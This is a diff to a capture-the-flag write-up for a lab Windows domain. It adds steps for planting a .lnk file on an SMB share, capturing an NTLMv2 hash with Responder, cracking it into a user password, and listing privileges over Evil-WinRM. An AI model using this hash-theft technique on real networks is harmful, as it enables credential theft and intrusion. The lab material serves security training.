@@ -167,10 +167,56 @@ SLINKY      10.1.219.178    445    DC01             [+] Created LNK file on the 
 
 **Sidenote:** I stuck here, because the responder never respond. After a few time, I tried again . The slinky doesn't work for me. But the ntlm_theft.py does work
 
-###
+```
+smb: \> put onemore.lnk
+putting file onemore.lnk as \onemore.lnk (2.1 kB/s) (average 2.1 kB/s)
+
+```
+
+#### What responder caught
+
+```
+[SMB] NTLMv2-SSP Hash     : h.grangon::BUILDINGMAGIC:e170e354682fdecc:E9FFC3981F84958201AFB80B4001391A:010100000000000000EBBE34CD97DD012BA34FCA0525521F0000000002000800580033005600410001001E00570049004E002D0031004900540035003800320037004C004A004E00430004003400570049004E002D0031004900540035003800320037004C004A004E0043002E0058003300560041002E004C004F00430041004C000300140058003300560041002E004C004F00430041004C000500140058003300560041002E004C004F00430041004C000700080000EBBE34CD97DD010600040002000000080030003000000000000000000000000040000020C3A82FB8F86777AC0B719D431B42DC6A9C6F61B8244C13EFB7AAD464C13B750A001000000000000000000000000000000000000900260063006900660073002F00310030002E003200300030002E003100340038002E003200310030000000000000000000
+```
+
+#### Cracked it
+
+```
+h.grangon:magic4ever
+```
+
+![](assets/Pasted%20image%2020261229200020.png)
+
+note:  h.grangon has the remote **permission**
+
+
+DOMAIN=BUILDINGMAGIC.LOCAL
+IP=10.1.219.178
+USER=h.grangon
+PASS=magic4ever
+## Post Exploitation 
+
+#### SeBackupPrivilege 
+
+```
+*Evil-WinRM* PS C:\Users\h.grangon\desktop> whoami /priv
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                    State
+============================= ============================== =======
+SeMachineAccountPrivilege     Add workstations to domain     Enabled
+SeBackupPrivilege             Back up files and directories  Enabled
+SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set Enabled
+*Evil-WinRM* PS C:\Users\h.grangon\desktop> 
+
+```
 
 ## Privilege Escalation 
-## Post Exploitation 
+
+
 ## Flags 
 ## Summary 
 ## References
